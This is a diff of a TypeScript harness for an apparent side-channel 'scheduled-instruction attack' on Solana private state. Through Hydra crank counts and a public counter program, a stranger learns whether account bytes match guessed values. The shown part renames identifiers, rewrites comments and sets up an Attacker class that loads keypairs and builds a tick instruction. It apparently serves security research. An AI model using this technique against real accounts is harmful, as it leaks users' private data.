@@ -1,8 +1,8 @@
-// The scheduled-instruction attack (doc 05, "Known leak"), through Hydra and through the
+// The scheduled-instruction attack, through Hydra and through the
 // Magic program's task scheduler. A stranger asks "do these bytes of this account equal
 // these values?" and learns the answer from a public effect: Hydra counts a crank's runs,
-// and a task ends with a tick of the S5 spike's public counter. Values asserted are kept in
-// memory only; evidence gets counts.
+// and a task ends with a tick of a small public counter program. Values asserted are kept in
+// memory only; the results get counts.
 import { Keypair, PublicKey, TransactionInstruction } from "@solana/web3.js";
 import { Buffer } from "node:buffer";
 import fs from "node:fs";
@@ -10,8 +10,8 @@ import os from "node:os";
 import { decodeCrank, EPHEMERAL_VAULT, HYDRA_PROGRAM, MAGIC_CONTEXT, MAGIC_PROGRAM, observer, type Per, randomBytes, sleep, u64 } from "./lib.ts";
 
 const LIGHTHOUSE = new PublicKey("L2TExMFKdjpN9kozasaurPirfHy9P8sbXoAN1qA3S95");
-const SPIKE = `${os.homedir()}/.config/solana/market-holdem/spike`;
-const SPIKE_PROGRAM = new PublicKey("AyptU6ohidL3o9FmQej6JAtHSssCNEeMBV6cbch15wA6");
+const COUNTER_KEYS = `${os.homedir()}/.config/solana/market-holdem/spike`;
+const COUNTER_PROGRAM = new PublicKey("AyptU6ohidL3o9FmQej6JAtHSssCNEeMBV6cbch15wA6");
 const u32 = (n: number) => { const b = Buffer.alloc(4); b.writeUInt32LE(n); return b; };
 const u16 = (n: number) => { const b = Buffer.alloc(2); b.writeUInt16LE(n); return b; };
 
@@ -29,14 +29,14 @@ export class Attacker {
   private live = new Set<string>();
   private tasks = new Set<bigint>();
   private constructor(readonly key: Keypair, readonly per: Per, readonly ticker: PublicKey, private readonly tick: TransactionInstruction) {}
-  /** The wallet S6 delegated to the TEE, so a stranger can pay crank rent on the PER. */
+  /** A wallet delegated to the TEE, so a stranger can pay crank rent on the PER. */
   static async open(): Promise<Attacker> {
-    const read = (n: string) => Keypair.fromSecretKey(Uint8Array.from(JSON.parse(fs.readFileSync(`${SPIKE}/${n}.json`, "utf8"))));
+    const read = (n: string) => Keypair.fromSecretKey(Uint8Array.from(JSON.parse(fs.readFileSync(`${COUNTER_KEYS}/${n}.json`, "utf8"))));
     const key = read("s6-sponsor"), owner = read("owner");
-    const ticker = PublicKey.findProgramAddressSync([Buffer.from("ticker"), owner.publicKey.toBuffer()], SPIKE_PROGRAM)[0];
-    const idl = JSON.parse(fs.readFileSync(new URL("../../spikes/per-spike/target/idl/per_spike.json", import.meta.url), "utf8"));
+    const ticker = PublicKey.findProgramAddressSync([Buffer.from("ticker"), owner.publicKey.toBuffer()], COUNTER_PROGRAM)[0];
+    const idl = JSON.parse(fs.readFileSync(new URL("./fixtures/counter-program.json", import.meta.url), "utf8"));
     const disc = Buffer.from(idl.instructions.find((i: any) => i.name === "advance").discriminator);
-    const tick = new TransactionInstruction({ programId: SPIKE_PROGRAM, keys: [{ pubkey: ticker, isSigner: false, isWritable: true }, { pubkey: new PublicKey("Sysvar1nstructions1111111111111111111111111"), isSigner: false, isWritable: false }], data: disc });
+    const tick = new TransactionInstruction({ programId: COUNTER_PROGRAM, keys: [{ pubkey: ticker, isSigner: false, isWritable: true }, { pubkey: new PublicKey("Sysvar1nstructions1111111111111111111111111"), isSigner: false, isWritable: false }], data: disc });
     return new Attacker(key, await observer(key), ticker, tick);
   }
   lamports = async () => (await this.per.account(this.key.publicKey))?.lamports ?? 0n;
